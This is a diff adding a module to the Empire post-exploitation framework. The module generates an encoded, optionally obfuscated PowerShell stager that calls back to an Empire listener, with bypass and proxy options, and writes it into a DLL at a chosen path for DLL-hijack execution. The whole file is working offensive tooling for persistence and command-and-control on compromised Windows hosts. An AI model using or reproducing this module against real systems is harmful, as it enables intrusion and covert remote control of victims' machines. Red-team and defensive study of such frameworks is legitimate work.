@@ -1,0 +1,52 @@
+from empire.server.core.exceptions import ModuleValidationException
+from empire.server.core.module_context import ModuleContext
+from empire.server.core.module_models import ModuleResult
+
+
+class Module:
+    @staticmethod
+    def generate(context: ModuleContext) -> ModuleResult:
+        params = context.params
+        # staging options
+        launcher_obfuscate = params["Obfuscate"]
+        launcher_obfuscate_command = params["ObfuscateCommand"]
+
+        module_name = "Write-HijackDll"
+
+        script_end = ";" + module_name + " "
+
+        # extract all of our options
+        listener_name = params["Listener"]
+        user_agent = params["UserAgent"]
+        proxy = params["Proxy"]
+        proxy_creds = params["ProxyCreds"]
+
+        # generate the launcher code
+        launcher = context.main_menu.stagergenv2.generate_launcher(
+            listener_name=listener_name,
+            language="powershell",
+            encode=True,
+            obfuscate=launcher_obfuscate,
+            obfuscation_command=launcher_obfuscate_command,
+            user_agent=user_agent,
+            proxy=proxy,
+            proxy_creds=proxy_creds,
+            bypasses=params["Bypasses"],
+        )
+
+        if launcher == "":
+            raise ModuleValidationException("Error in launcher command generation.")
+
+        out_file = params["DllPath"]
+        script_end += f' -Command "{launcher}"'
+        script_end += f" -DllPath {out_file}"
+
+        outputf = params.get("OutputFunction", "Out-String")
+        script_end += (
+            f" | {outputf} | "
+            + '%{$_ + "`n"};"`n'
+            + str(context.module.name.split("/")[-1])
+            + ' completed!"'
+        )
+
+        return context.finish(script_end)
